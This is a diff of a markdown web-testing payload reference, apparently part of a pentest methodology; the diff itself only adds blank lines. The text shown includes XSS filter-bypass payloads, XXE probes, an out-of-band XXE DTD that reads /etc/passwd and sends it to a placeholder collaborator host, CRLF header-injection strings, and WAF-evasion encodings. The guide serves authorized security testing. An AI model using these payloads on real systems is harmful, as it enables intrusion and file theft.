@@ -7,7 +7,6 @@
 
 ## Table of Contents
 
-
 1. [XSS — by reflection context](#xss)
 2. [SQL Injection — by DB and technique](#sqli)
 3. [SSRF — by filter bypass type](#ssrf)
@@ -33,6 +32,7 @@ Initial probe set (4 payloads):
 ```
 
 **If `<script>` is filtered (observe stripped vs encoded):**
+
 ```
 <img src=x onerror=alert(document.domain)>
 <details open ontoggle=alert(1)>
@@ -58,12 +58,14 @@ Initial probe set:
 ```
 
 **If `"` is encoded but `'` is not:**
+
 ```
 ' onmouseover='alert(1)
 ' onfocus='alert(1)' autofocus='
 ```
 
 **If attribute is unquoted (e.g., `<input value=FUZZ>`):**
+
 ```
 x onmouseover=alert(1)
 x/onclick=alert(1)
@@ -96,6 +98,7 @@ data:text/html,<script>alert(1)</script>
 ```
 
 **If `javascript:` is filtered:**
+
 ```
 JaVaScRiPt:alert(1)
 java&#x09;script:alert(1)          ← tab encoded
@@ -384,6 +387,7 @@ C:\windows\win.ini
 <!DOCTYPE test [<!ENTITY probe "vuln0probe1">]>
 <root><item>&probe;</item></root>
 ```
+
 If `vuln0probe1` appears in response → XXE confirmed.
 
 ### File Read
@@ -404,7 +408,9 @@ If `vuln0probe1` appears in response → XXE confirmed.
 ]>
 <root/>
 ```
+
 `evil.dtd` content:
+
 ```xml
 <!ENTITY % file SYSTEM "file:///etc/passwd">
 <!ENTITY % exfil "<!ENTITY &#x25; send SYSTEM 'http://[collaborator]/?d=%file;'>">
@@ -433,6 +439,7 @@ param=%0d%0aX-Vuln0Probe:%20injected
 param=%0aX-Vuln0Probe:%20injected
 param=%0d%0a%0d%0a<html>injected</html>
 ```
+
 Check raw response headers for `X-Vuln0Probe`.
 
 ### Response Splitting (HTTP/1.1)
@@ -461,6 +468,7 @@ These patterns apply *across all vector types* when initial payloads are filtere
 
 **Step 1: Identify what exactly is blocked**
 Send individual characters/keywords, not combined payloads:
+
 ```
 Probe 1: <
 Probe 2: script
@@ -469,9 +477,11 @@ Probe 4: <script>
 Probe 5: alert
 Probe 6: alert(1)
 ```
+
 Find the *minimum blocked unit* — this tells you what to bypass.
 
 **Step 2: Apply encoding ladder**
+
 ```
 Level 1: Raw                    <script>
 Level 2: HTML entity            &lt;script&gt;
@@ -489,6 +499,7 @@ If the blocked payload doesn't work in one context, probe whether the same value
 
 **Step 4: Alternative syntax**
 For every blocked element, enumerate syntactic alternatives:
+
 ```
 alert(1)      → alert`1`  | confirm(1) | prompt(1) | (1)
 <script>      → <svg> | <img> | <details> | <video>
@@ -499,6 +510,7 @@ SLEEP(5)      → BENCHMARK(10000000,MD5(1))
 ### Documenting Derived Payloads
 
 For each adapted payload, record:
+
 ```
 Source observation: [what the server did to original payload]
 Hypothesis:         [what filtering rule is in place]
